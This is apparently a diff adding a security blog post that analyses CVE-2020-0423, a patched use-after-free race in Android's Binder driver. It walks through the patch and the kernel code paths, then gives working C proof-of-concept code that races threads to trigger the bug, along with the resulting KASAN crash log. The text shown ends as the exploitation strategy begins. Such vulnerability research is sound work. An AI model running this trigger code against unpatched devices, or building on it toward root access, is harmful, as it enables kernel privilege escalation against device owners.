@@ -1,0 +1,1452 @@
+## Exploiting a Single Instruction Race Condition in Binder
+
+#### Post by Maxime Peterlin, Philip Pettersson, Alexandre Adamski, and Alex Radocea
+
+## Introduction
+
+In the [Android Security Bulletin of October](https://source.android.com/security/bulletin/2020-10-01), the vulnerability [CVE-2020-0423](https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2020-0423) was made public with the following description:
+
+> In binder_release_work of binder.c, there is a possible use-after-free due to improper locking. This could lead to local escalation of privilege in the kernel with no additional execution privileges needed. User interaction is not needed for exploitation.
+
+**CVE-2020-0423** is [yet](https://labs.bluefrostsecurity.de/blog/2020/03/31/cve-2020-0041-part-1-sandbox-escape/) [another](https://googleprojectzero.blogspot.com/2019/11/bad-binder-android-in-wild-exploit.html) vulnerability in Android that can lead to privilege escalation. In this post, we will describe the bug and construct an exploit that can be used to gain root privileges on an Android device.
+
+## Root Cause Analysis of CVE-2020-0423
+
+### A Brief Overview of Binder
+
+Processes on Android are isolated and cannot access each other's memory directly. However they might require to, whether it's for exchanging data between a client and a server or simply to share information between two processes.
+
+Interprocess communication on Android is performed by **Binder**. This kernel component provides a user-accessible character device which can be used to call routines in remote process and pass arguments to it. Binder acts as a proxy between two tasks and is also responsible, among others, for handling memory allocations during data exchange as well as managing shared object's lifespans.
+
+If you're not familiar with Binder's internals, we invite you to read articles on the subject, such as [Synacktiv's "Binder Transactions In The Bowels of the Linux Kernel"](https://www.synacktiv.com/en/publications/binder-transactions-in-the-bowels-of-the-linux-kernel). It will come in handy to understand the rest of this post.
+
+### Patch Analysis and Brief Explanation
+
+The [patch](https://github.com/torvalds/linux/commit/f3277cbfba763cd2826396521b9296de67cf1bbc#diff-8aa818b39daaf6497eaab2ec0b404bcabf43616362fe9551ed7dd2278682af08) for CVE-2020-0423 was upstreamed on October 10th in the Linux kernel with the following commit message:
+
+> binder: fix UAF when releasing todo list
+>
+> When releasing a thread todo list when tearing down a binder_proc, the following race was possible which could result in a use-after-free:
+>
+> 1.  Thread 1: enter binder_release_work from binder_thread_release
+> 2.  Thread 2: binder_update_ref_for_handle() -> binder_dec_node_ilocked()
+> 3.  Thread 2: dec nodeA --> 0 (will free node)
+> 4.  Thread 1: ACQ inner_proc_lock
+> 5.  Thread 2: block on inner_proc_lock
+> 6.  Thread 1: dequeue work (BINDER_WORK_NODE, part of nodeA)
+> 7.  Thread 1: REL inner_proc_lock
+> 8.  Thread 2: ACQ inner_proc_lock
+> 9.  Thread 2: todo list cleanup, but work was already dequeued
+> 10. Thread 2: free node
+> 11. Thread 2: REL inner_proc_lock
+> 12. Thread 1: deref w->type (UAF)
+>
+> The problem was that for a BINDER_WORK_NODE, the binder_work element must not be accessed after releasing the inner_proc_lock while processing the todo list elements since another thread might be handling a deref on the node containing the binder_work element leading to the node being freed.
+
+It gives a rough overview of the different steps required to trigger a Use-After-Free, or UAF, using this bug. These steps will be detailed in the next section, for now let's look at the patch to understand where the vulnerability comes from.
+
+In essence, what this patch does is to inline the content of the function `binder_dequeue_work_head` in `binder_release_work`. The only difference being that the `type` field of the `binder_work` struct is read while the lock on `proc` is still held.
+
+```
+// Before the patch
+
+static struct binder_work *binder_dequeue_work_head(
+                    struct binder_proc *proc,
+                    struct list_head *list)
+{
+    struct binder_work *w;
+
+    binder_inner_proc_lock(proc);
+    w = binder_dequeue_work_head_ilocked(list);
+    binder_inner_proc_unlock(proc);
+    return w;
+}
+
+static void binder_release_work(struct binder_proc *proc,
+                struct list_head *list)
+{
+    struct binder_work *w;
+
+    while (1) {
+        w = binder_dequeue_work_head(proc, list);
+        /*
+         * From this point on, there is no lock on `proc` anymore
+         * which means `w` could have been freed in another thread and
+         * therefore be pointing to dangling memory.
+         */
+        if (!w)
+            return;
+
+        switch (w->type) { /* <--- Use-after-free occurs here */
+
+// [...]
+```
+
+```
+// After the patch
+
+static void binder_release_work(struct binder_proc *proc,
+                struct list_head *list)
+{
+    struct binder_work *w;
+    enum binder_work_type wtype;
+
+    while (1) {
+        binder_inner_proc_lock(proc);
+        /*
+         * Since the lock on `proc` is held while calling
+         * `binder_dequeue_work_head_ilocked` and reading the `type` field of
+         * the resulting `binder_work` stuct, we can be sure its value has not
+         * been tampered with.
+         */
+        w = binder_dequeue_work_head_ilocked(list);
+        wtype = w ? w->type : 0;
+        binder_inner_proc_unlock(proc);
+        if (!w)
+            return;
+
+        switch (wtype) { /* <--- Use-after-free not possible anymore */
+
+// [...]
+```
+
+Before this patch, it was possible to dequeue a `binder_work` struct, have another thread free and reallocate it to then change the control flow of `binder_release_work`. The next section will try to give a more thorough explanation as to why this behavior occurs and how it can be triggered arbitrarily.
+
+### In-Depth Analysis
+
+In this section, as an example, let's imagine that there are two processes communicating using binder: a sender and a receiver.
+
+At this point, there are three prerequisites to trigger the bug:
+
+1.  a call to `binder_release_work` from the sender's thread
+2.  a `binder_work` structure to dequeue from the sender thread's `todo` list
+3.  a free on the `binder_work` structure from the receiver thread
+
+Let's go over them one by one and try to figure out a way to fulfill them.
+
+#### Calling `binder_release_work`
+
+This prerequisite is pretty straightforward. As explained earlier, `binder_release_work` is part of the clean up routine when a task is done using binder. It can be called explicitly in a thread using the ioctl command `BINDER_THREAD_EXIT`.
+
+```
+// Userland code from the exploit
+
+int binder_fd = open("/dev/binder", O_RDWR);
+// [...]
+ioctl(binder_fd, BINDER_THREAD_EXIT, 0);
+```
+
+This ioctl will end up calling the kernel function [`binder_ioctl`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#4977) located at `drivers/android/binder.c`.
+
+`binder_ioctl` will then reach the [`BINDER_THREAD_EXIT`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#5038) case and call `binder_thread_release`. `thread` is a `binder_thread` structure containing information about the current thread which made the `ioctl` call.
+
+```
+static long binder_ioctl(struct file *filp, unsigned int cmd, unsigned long arg)
+{
+    // [...]
+
+    case BINDER_THREAD_EXIT:
+        binder_debug(BINDER_DEBUG_THREADS, "%d:%d exit\n",
+                    proc->pid, thread->pid);
+        binder_thread_release(proc, thread);
+        thread = NULL;
+        break;
+
+    // [...]
+```
+
+Near the end of [`binder_thread_release`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#4691) appears the call to [`binder_release_work`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#4772).
+
+```
+static int binder_thread_release(struct binder_proc *proc,
+                 struct binder_thread *thread)
+{
+    // [...]
+
+    binder_release_work(proc, &thread->todo);
+    binder_thread_dec_tmpref(thread);
+    return active_transactions;
+}
+```
+
+Notice that the call to [`binder_release_work`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#4551) has the value `&thread->todo` for the parameter `struct list_head *list`. This will become relevant in the following section when we try to populate this list with `binder_work` structures.
+
+```
+static void binder_release_work(struct binder_proc *proc,
+                struct list_head *list)
+{
+    struct binder_work *w;
+
+    while (1) {
+        w = binder_dequeue_work_head(proc, list); /* dequeues from thread->todo */
+        if (!w)
+            return;
+
+    // [...]
+```
+
+Now that we know how to trigger the vulnerable function, let's determine how we can fill the `thread->todo` list with arbitrary `binder_work` structures.
+
+#### Dequeueing a `binder_work` Structure of the Sender Thread
+
+`binder_work` structures are enqueued into `thread->todo` at two locations:
+
+1.  [`binder_enqueue_deferred_thread_work_ilocked`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#824)
+
+```
+static void
+binder_enqueue_deferred_thread_work_ilocked(struct binder_thread *thread,
+                        struct binder_work *work)
+{
+    binder_enqueue_work_ilocked(work, &thread->todo);
+}
+```
+
+1.  [`binder_enqueue_thread_work_ilocked`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#842)
+
+```
+static void
+binder_enqueue_thread_work_ilocked(struct binder_thread *thread,
+                   struct binder_work *work)
+{
+    binder_enqueue_work_ilocked(work, &thread->todo);
+    thread->process_todo = true;
+}
+```
+
+These functions are used in different places in the code, but an interesting code path is the one starting in [`binder_translate_binder`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#2524). This function is called when a thread sends a transaction containing a `BINDER_TYPE_BINDER` or a `BINDER_TYPE_WEAK_BINDER`.
+
+A binder node is created from this binder object and the reference counter for the process on the receiving end is increased. As long as the receiving process holds a reference to this node, it will stay alive in Binder's memory. However, if the process releases the reference, the node is destroyed, which is what we will try to achieve later on to trigger the UAF.
+
+First, let's explain how the binder node and the `thread->todo` list are related in the call to [`binder_inc_ref_for_node`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#2553).
+
+```
+static int binder_translate_binder(struct flat_binder_object *fp,
+                   struct binder_transaction *t,
+                   struct binder_thread *thread)
+{
+    // [...]
+    ret = binder_inc_ref_for_node(target_proc, node,
+            fp->hdr.type == BINDER_TYPE_BINDER,
+            &thread->todo, &rdata);
+    // [...]
+}
+```
+
+`binder_inc_ref_for_node` parameters are as follows:
+
+- `struct binder_proc *proc`: process that will hold a reference to the node
+- `struct binder_node *node`: target node
+- `bool strong`: true=strong reference, false=weak reference
+- `struct list_head *target_list`: worklist to use if node is incremented
+- `struct binder_ref_data *rdata`: the id/refcount data for the ref
+
+`target_list` in our current path is `thread->todo`. This parameter is only used in `binder_inc_ref_for_node` in the call to `binder_inc_ref_olocked`.
+
+```
+static int binder_inc_ref_for_node(struct binder_proc *proc,
+            struct binder_node *node,
+            bool strong,
+            struct list_head *target_list,
+            struct binder_ref_data *rdata)
+{
+    // [...]
+    ret = binder_inc_ref_olocked(ref, strong, target_list);
+    // [...]
+}
+```
+
+[`binder_inc_ref_olocked`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1745) then calls `binder_inc_node` whether it's a weak or a strong reference.
+
+```
+static int binder_inc_ref_olocked(struct binder_ref *ref, int strong,
+                  struct list_head *target_list)
+{
+    // [...]
+            // Strong ref path
+            ret = binder_inc_node(ref->node, 1, 1, target_list);
+    // [...]
+            // Weak ref path
+            ret = binder_inc_node(ref->node, 0, 1, target_list);
+    // [...]
+
+}
+```
+
+[`binder_inc_node`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1431) is a simple wrapper around `binder_inc_node_nilocked` holding a lock on the current node.
+
+`binder_inc_node_nilocked` finally calls:
+
+- [`binder_enqueue_deferred_thread_work_ilocked`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1410) if there is a strong reference on the node
+- [`binder_enqueue_work_ilocked`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1425) if there is a weak reference on the node
+
+In practice, it does not matter whether the reference is weak or strong.
+
+```
+static int binder_inc_node_nilocked(struct binder_node *node, int strong,
+                    int internal,
+                    struct list_head *target_list)
+{
+    // [...]
+    if (strong) {
+        // [...]
+        if (!node->has_strong_ref && target_list) {
+            // [...]
+            binder_enqueue_deferred_thread_work_ilocked(thread,
+                                   &node->work);
+        }
+    } else {
+        // [...]
+        if (!node->has_weak_ref && list_empty(&node->work.entry)) {
+            // [...]
+            binder_enqueue_work_ilocked(&node->work, target_list);
+        }
+    }
+    return 0;
+}
+```
+
+Notice here that it's actually the `node->work` field that is enqueued in the `thread->todo` list and not just a plain `binder_work` structure. It's because [`binder_node`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#319) embeds a [`binder_work`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#322) structure. This means that, to trigger the bug, we don't want to free a specific `binder_work` structure, but a whole `binder_node`.
+
+At this stage, we know how to arbitrarily fill the `thread->todo` list and how to call the vulnerable function `binder_release_work` to access a potentially freed `binder_work`/`binder_node` structure. The only step that remains is to figure out a way to free a `binder_node` we allocated in our thread.
+
+#### Freeing the `binder_work` Structure From the Receiver Thread
+
+Up to this point, we only looked at the sending thread's side. Now we'll explain what needs to happen on the receiving end for the node to be freed.
+
+The function responsible for freeing a node is [`binder_free_node`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1376).
+
+```
+static void binder_free_node(struct binder_node *node)
+{
+    kfree(node);
+    binder_stats_deleted(BINDER_STAT_NODE);
+}
+```
+
+This function is called in different places in the code, but an interesting path to follow is when binder receives a `BC_FREE_BUFFER` transaction command. The reason for choosing this code path in particular is twofold.
+
+- The first thing to note is that not all processes are allowed to register as a binder service. While it's still possible to do it by [abusing the ITokenManager service](https://labs.bluefrostsecurity.de/blog/2020/04/08/cve-2020-0041-part-2-escalating-to-root/), we chose to use the already registered services (e.g. `servicemanager`, `gpuservice`, etc.).
+- The second reason is that since we chose to communicate with existing services, we would have to use an existing code path inside one of those that would let us free a node.
+
+Fortunately, this is the case for `BC_FREE_BUFFER` which is used by the binder service to clean up once the transaction has been handled. An example with [`servicemanager`](https://android.googlesource.com/platform/frameworks/native/+/5516d77f61c0553f20b7332842863bc511a97074/cmds/servicemanager/binder.c) is given below.
+
+In [`binder_parse`](https://android.googlesource.com/platform/frameworks/native/+/5516d77f61c0553f20b7332842863bc511a97074/cmds/servicemanager/binder.c#229), when [replying to a transaction](https://android.googlesource.com/platform/frameworks/native/+/5516d77f61c0553f20b7332842863bc511a97074/cmds/servicemanager/binder.c#256), service manager will either call `binder_free_buffer`, if it's a one-way transaction, or `binder_send_reply`.
+
+```
+int binder_parse(struct binder_state *bs, struct binder_io *bio,
+                 uintptr_t ptr, size_t size, binder_handler func)
+{
+        // [...]
+        switch(cmd) {
+        // [...]
+        case BR_TRANSACTION_SEC_CTX:
+        case BR_TRANSACTION: {
+            // [...]
+            if (func) {
+                // [...]
+                if (txn.transaction_data.flags & TF_ONE_WAY) {
+                    binder_free_buffer(bs, txn.transaction_data.data.ptr.buffer);
+                } else {
+                    binder_send_reply(bs, &reply, txn.transaction_data.data.ptr.buffer, res);
+                }
+            }
+            break;
+        }
+        // [...]
+```
+
+In both cases, `servicemanager` will answer with a `BC_FREE_BUFFER`. Now we can describe how this command is able to free the binder node that was created by the sending thread.
+
+When the targeted service answers back with a `BC_FREE_BUFFER`, the transaction is handled by [`binder_thread_write`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#3643). The execution flow will reach the [`BC_FREE_BUFFER`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#3804) case and, at the end, will call [`binder_transaction_buffer_release`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#3860)
+
+```
+static int binder_thread_write(struct binder_proc *proc,
+            struct binder_thread *thread,
+            binder_uintptr_t binder_buffer, size_t size,
+            binder_size_t *consumed)
+{
+        // [...]
+        case BC_FREE_BUFFER: {
+            // [...]
+            binder_transaction_buffer_release(proc, buffer, 0, false);
+            // [...]
+        }
+        // [...]
+```
+
+[`binder_transaction_buffer_release`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#2365) will then look at the type of the object stored in the buffer, in our case a `BINDER_TYPE_WEAK_HANDLE` or `BINDER_TYPE_HANDLE` (because binder objects are translated to handles when they go through binder), and start freeing them.
+
+```
+static void binder_transaction_buffer_release(struct binder_proc *proc,
+                          struct binder_buffer *buffer,
+                          binder_size_t failed_at,
+                          bool is_failure)
+{
+        // [...]
+        switch (hdr->type) {
+        // [...]
+        case BINDER_TYPE_HANDLE:
+        case BINDER_TYPE_WEAK_HANDLE: {
+            struct flat_binder_object *fp;
+            struct binder_ref_data rdata;
+            int ret;
+            fp = to_flat_binder_object(hdr);
+            ret = binder_dec_ref_for_handle(proc, fp->handle,
+                hdr->type == BINDER_TYPE_HANDLE, &rdata);
+            // [...]
+        } break;
+        // [...]
+```
+
+[`binder_transaction_buffer_release`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#2430) calls [`binder_dec_ref_for_handle`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1918), which is a wrapper for [`binder_update_ref_for_handle`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1875).
+
+`binder_update_ref_for_handle` will decrement the reference on the handle, and therefore on the binder node, with [`binder_dec_ref_olocked`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#1777).
+
+```
+static int binder_update_ref_for_handle(struct binder_proc *proc,
+        uint32_t desc, bool increment, bool strong,
+        struct binder_ref_data *rdata)
+{
+    // [...]
+    if (increment)
+        ret = binder_inc_ref_olocked(ref, strong, NULL);
+    else
+        /* 
+         * Decrements the reference count by one and returns true since it
+         * dropped to zero
+         */
+        delete_ref = binder_dec_ref_olocked(ref, strong);
+    // [...]
+    /* delete_ref is true, the binder node is freed */
+    if (delete_ref)
+        binder_free_ref(ref);
+    return ret;
+    // [...]
+}
+```
+
+The binder node is finally freed after the call to `binder_free_node`.
+
+```
+static void binder_free_ref(struct binder_ref *ref)
+{
+    if (ref->node)
+        binder_free_node(ref->node);
+    kfree(ref->death);
+    kfree(ref);
+}
+```
+
+### CVE-2020-0423 in a Nutshell
+
+To wrap up the analysis of the vulnerability, and before jumping into its exploitation, here's a brief rundown of the steps required to trigger the use-after-free.
+
+First we need a user-controlled thread that will send transactions to a system-controlled binder service (e.g. `servicemanager`). The sender creates a transaction containing a `BINDER_TYPE_BINDER` and sends it to binder. Binder creates a `binder_node` corresponding to the `BINDER_TYPE_BINDER` object and sends it to `servicemanager`.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/trigger_step1.png)
+
+Right after, the sender stops the communication with binder using `BINDER_THREAD_EXIT` which will initiate the clean up process, ultimately calling the vulnerable function `binder_release_work` that will dequeue the binder node from the `thread->todo` list.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/trigger_step2.png)
+
+Finally, if the timing is right, the receiver will respond to our previous transaction with a `BC_FREE_BUFFER` freeing the binder node right after it's been dequeued and right before it's been used.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/trigger_step3.png)
+
+At this point, with some spraying, it would be possible to replace the binder node with another object and take control of the `type` field in the `binder_work` structure to modify the execution flow of binder.
+
+```
+static void binder_release_work(struct binder_proc *proc,
+                struct list_head *list)
+{
+    struct binder_work *w;
+
+    while (1) {
+        w = binder_dequeue_work_head(proc, list);
+        if (!w)
+            return;
+
+        switch (w->type) { /* <--- Use-after-free occurs here */
+
+// [...]
+```
+
+The next section will explain how to trigger this vulnerability with a simple proof of concept before detailing a full exploit that can be used to get root access on a Pixel 4 device.
+
+## Exploiting the Vulnerability
+
+### Writing a Proof of Concept
+
+Before trying to write a complete exploit for this vulnerability, let's try to trigger the bug a KASAN-enabled kernel running on a Pixel 4 device. The steps to build a KASAN kernel for a Pixel device are detailed [here](https://source.android.com/devices/tech/debug/kasan-kcov).
+
+The proof of concept can be divided into three stages:
+
+1.  generating a transaction capable of triggering the bug
+2.  sending the transaction and `BINDER_THREAD_EXIT` to binder
+3.  using multiple threads to trigger the race condition more effectively
+
+First, let's have a look at the transaction we need to send. It requires at least one `BINDER_TYPE_BINDER`, or `BINDER_TYPE_WEAK_BINDER`, object. It's possible to send more than one to up the chances of triggering the bug, since the more nodes there are in `thread->todo` the likelier a given transaction can trigger the bug.
+
+Following binder transactions format, we could generate one with the following layout:
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/transaction_layout.png)
+
+The following function can be used to create a transaction such as the one represented above.
+
+```
+/*
+ * Generates a binder transaction able to trigger the bug
+ */
+static inline void init_binder_transaction(int nb) {
+    /*
+     * Writes `nb` times a BINDER_TYPE_BINDER object in the object buffer
+     * and updates the offsets in the offset buffer accordingly
+     */
+    for (int i = 0; i < nb; i++) {
+        struct flat_binder_object *fbo =
+            (struct flat_binder_object *)((void*)(MEM_ADDR + 0x400LL + i*sizeof(*fbo)));
+        fbo->hdr.type = BINDER_TYPE_BINDER;
+        fbo->binder = i;
+        fbo->cookie = i;
+        uint64_t *offset = (uint64_t *)((void *)(MEM_ADDR + OFFSETS_START + 8LL*i));
+        *offset = i * sizeof(*fbo);
+    }
+
+    /*
+     * Binder transaction data referencing the offset and object buffers
+     */
+    struct binder_transaction_data btd2 = {
+        .flags = TF_ONE_WAY, /* we don't need a reply */
+        .data_size = 0x28 * nb,
+        .offsets_size = 8 * nb,
+        .data.ptr.buffer = MEM_ADDR  + 0x400,
+        .data.ptr.offsets = MEM_ADDR + OFFSETS_START,
+    };
+
+    uint64_t txn_size = sizeof(uint32_t) + sizeof(btd2);
+
+    /* Transaction command */
+    *(uint32_t*)(MEM_ADDR + 0x200) = BC_TRANSACTION;
+    memcpy((void*)(MEM_ADDR + 0x204), &btd2, sizeof(btd2));
+
+    /* Binder write/read structure sent to binder */
+    struct binder_write_read bwr = {
+        .write_size = txn_size * (1), // 1 txno
+        .write_buffer = MEM_ADDR + 0x200
+    };
+    memcpy((void*)(MEM_ADDR + 0x100), &bwr, sizeof(bwr));
+}
+```
+
+The next step is to open a communication channel with binder, send the transaction and close it with `BINDER_THREAD_EXIT`:
+
+```
+void *trigger_thread_func(void *argp) {
+    unsigned long id = (unsigned long)argp;
+    int ret = 0;
+    int binder_fd = -1;
+    int binder_fd_copy = -1;
+
+    // Opening binder device
+    binder_fd = open("/dev/binder", O_RDWR);
+    if (binder_fd < 0)
+        perror("An error occured while opening binder");
+
+    for (;;) {
+        // Refill the memory region with the transaction
+        init_binder_transaction(1);
+        // Copying the binder fd
+        binder_fd_copy = dup(binder_fd);
+        // Sending the transaction
+        ret = ioctl(binder_fd_copy, BINDER_WRITE_READ, MEM_ADDR + 0x100);
+        if (ret != 0)
+            debug_printf("BINDER_WRITE_READ did not work: %d", ret);
+        // Binder thread exit
+        ret = ioctl(binder_fd_copy, BINDER_THREAD_EXIT, 0);
+        if (ret != 0)
+            debug_printf("BINDER_WRITE_EXIT did not work: %d", ret);
+        // Closing binder device
+        close(binder_fd_copy);
+    }
+
+    return NULL;
+}
+```
+
+Finally, let's start multiple threads to try to trigger the bug quicker.
+
+```
+int main() {
+    pthread_t trigger_threads[NB_TRIGGER_THREADS];
+
+    // Memory region for binder transactions
+    mmap((void*)MEM_ADDR, MEM_SIZE, PROT_READ | PROT_WRITE,
+         MAP_PRIVATE | MAP_FIXED | MAP_ANONYMOUS, -1, 0);
+
+    // Init random
+    srand(time(0));
+
+    // Get rid of stdout/stderr buffering
+    setvbuf(stdout, NULL, _IONBF, 0);
+    setvbuf(stderr, NULL, _IONBF, 0);
+
+    // Starting trigger threads
+    debug_print("Starting trigger threads");
+    for (unsigned long i = 0; i < NB_TRIGGER_THREADS; i++) {
+        pthread_create(&trigger_threads[i], NULL, trigger_thread_func, (void*)i);
+    }
+    // Waiting for trigger threads
+    for (int i = 0; i < NB_TRIGGER_THREADS; i++)
+        pthread_join(trigger_threads[i], NULL);
+
+    return 0;
+}
+```
+
+After starting the PoC, on a vulnerable KASAN-enabled kernel, the following message should appear in `dmesg` after some time if the the bug was successfully triggered:
+
+```
+<3>[81169.367408] c6  20464 ==================================================================
+<3>[81169.367435] c6  20464 BUG: KASAN: use-after-free in binder_release_work+0x84/0x1b8
+<3>[81169.367469] c6  20464 Read of size 4 at addr ffffffc053e45850 by task poc/20464
+<3>[81169.367481] c6  20464
+<4>[81169.367498] c6  20464 CPU: 6 PID: 20464 Comm: poc Tainted: G S      W       4.14.170-g551313822-dirty_audio-g199e9bf #1
+<4>[81169.367507] c6  20464 Hardware name: Qualcomm Technologies, Inc. SM8150 V2 PM8150 Google Inc. MSM sm8150 Flame (DT)
+<4>[81169.367514] c6  20464 Call trace:
+<4>[81169.367530] c6  20464  dump_backtrace+0x0/0x380
+<4>[81169.367541] c6  20464  show_stack+0x20/0x2c
+<4>[81169.367554] c6  20464  dump_stack+0xc4/0x11c
+<4>[81169.367576] c6  20464  print_address_description+0x70/0x240
+<4>[81169.367594] c6  20464  kasan_report_error+0x1a0/0x204
+<4>[81169.367605] c6  20464  kasan_report_error+0x0/0x204
+<4>[81169.367619] c6  20464  __asan_load4+0x80/0x84
+<4>[81169.367631] c6  20464  binder_release_work+0x84/0x1b8
+<4>[81169.367644] c6  20464  binder_thread_release+0x2ac/0x2e0
+<4>[81169.367655] c6  20464  binder_ioctl+0x9a4/0x122c
+<4>[81169.367680] c6  20464  do_vfs_ioctl+0x7c8/0xefc
+<4>[81169.367693] c6  20464  SyS_ioctl+0x68/0xa0
+<4>[81169.367716] c6  20464  el0_svc_naked+0x34/0x38
+<3>[81169.367725] c6  20464
+<3>[81169.367734] c6  20464 Allocated by task 20464:
+<4>[81169.367747] c6  20464  kasan_kmalloc+0xe0/0x1ac
+<4>[81169.367761] c6  20464  kmem_cache_alloc_trace+0x3b8/0x454
+<4>[81169.367774] c6  20464  binder_new_node+0x4c/0x394
+<4>[81169.367802] c6  20464  binder_transaction+0x2398/0x4308
+<4>[81169.367816] c6  20464  binder_ioctl_write_read+0xc28/0x4dc8
+<4>[81169.367826] c6  20464  binder_ioctl+0x650/0x122c
+<4>[81169.367836] c6  20464  do_vfs_ioctl+0x7c8/0xefc
+<4>[81169.367846] c6  20464  SyS_ioctl+0x68/0xa0
+<4>[81169.367862] c6  20464  el0_svc_naked+0x34/0x38
+<3>[81169.367868] c6  20464
+<4>[81169.367936] c7  20469 CPU7: update max cpu_capacity 989
+<3>[81169.368496] c6  20464 Freed by task 594:
+<4>[81169.368518] c6  20464  __kasan_slab_free+0x13c/0x21c
+<4>[81169.368534] c6  20464  kasan_slab_free+0x10/0x1c
+<4>[81169.368549] c6  20464  kfree+0x248/0x810
+<4>[81169.368564] c6  20464  binder_free_ref+0x30/0x64
+<4>[81169.368584] c6  20464  binder_update_ref_for_handle+0x294/0x2b0
+<4>[81169.368600] c6  20464  binder_transaction_buffer_release+0x46c/0x7a0
+<4>[81169.368616] c6  20464  binder_ioctl_write_read+0x21d0/0x4dc8
+<4>[81169.368653] c6  20464  binder_ioctl+0x650/0x122c
+<4>[81169.368667] c6  20464  do_vfs_ioctl+0x7c8/0xefc
+<4>[81169.368684] c6  20464  SyS_ioctl+0x68/0xa0
+<4>[81169.368697] c6  20464  el0_svc_naked+0x34/0x38
+<3>[81169.368704] c6  20464
+<3>[81169.368735] c6  20464 The buggy address belongs to the object at ffffffc053e45800
+<3>[81169.368735] c6  20464  which belongs to the cache kmalloc-256 of size 256
+<3>[81169.368753] c6  20464 The buggy address is located 80 bytes inside of
+<3>[81169.368753] c6  20464  256-byte region [ffffffc053e45800, ffffffc053e45900)
+<3>[81169.368767] c6  20464 The buggy address belongs to the page:
+<0>[81169.368779] c6  20464 page:ffffffbf014f9100 count:1 mapcount:0 mapping:          (null) index:0x0 compound_mapcount: 0
+<0>[81169.368804] c6  20464 flags: 0x10200(slab|head)
+<1>[81169.368824] c6  20464 raw: 0000000000010200 0000000000000000 0000000000000000 0000000100150015
+<1>[81169.368843] c6  20464 raw: ffffffbf04e39e00 0000000e00000002 ffffffc148c0fa00 0000000000000000
+<1>[81169.368867] c6  20464 page dumped because: kasan: bad access detected
+<3>[81169.368882] c6  20464
+<3>[81169.368894] c6  20464 Memory state around the buggy address:
+<3>[81169.368910] c6  20464  ffffffc053e45700: fb fb fb fb fb fb fb fb fb fb fb fb fb fb fb fb
+<3>[81169.368955] c6  20464  ffffffc053e45780: fc fc fc fc fc fc fc fc fc fc fc fc fc fc fc fc
+<3>[81169.368984] c6  20464 >ffffffc053e45800: fb fb fb fb fb fb fb fb fb fb fb fb fb fb fb fb
+<3>[81169.368997] c6  20464                                                  ^
+<3>[81169.369012] c6  20464  ffffffc053e45880: fb fb fb fb fb fb fb fb fb fb fb fb fb fb fb fb
+<3>[81169.369037] c6  20464  ffffffc053e45900: fc fc fc fc fc fc fc fc fc fc fc fc fc fc fc fc
+<3>[81169.369049] c6  20464 ==================================================================
+```
+
+### Exploitation Strategy
+
+It's one thing to trigger the use-after-free, but it's a whole other story to reach code execution using it. This section will try to explain how the bug can be exploited one step at a time and with, hopefully, enough details to understand the general thought process.
+
+Our tests will be performed on a Pixel 4 device running the latests Android 10 factory image `QQ3A.200805.001` released in August 2020, with no security updates. This factory image can be found on the [Google developers website](https://developers.google.com/android/images#flame).
+
+#### Use-After-Frees and the SLUB Allocator
+
+The general idea behind a use-after-free, as its name suggests, is to keep using a dynamically-allocated object after it's been freed. What makes it interesting is that this freed object can now be replaced by another of a different layout to create a type confusion on specific fields of the original structure. Now when the exploited program continues to run, it will use the object that has been reallocated as if it was the original one, which could lead to a redirection of the execution flow.
+
+Exploiting a use-after-free is highly dependent on the dynamic allocation system used. Android uses a system called the SLUB allocator.
+
+Since this article is not about explaining how the SLUB allocator works, if you're not already familiar with it, we invite you to read resources on the subject, such as [this one](https://github.com/PaoloMonti42/salt/blob/master/docs/0x00_SLUB_refresher.md), to fully understand the rest of this post.
+
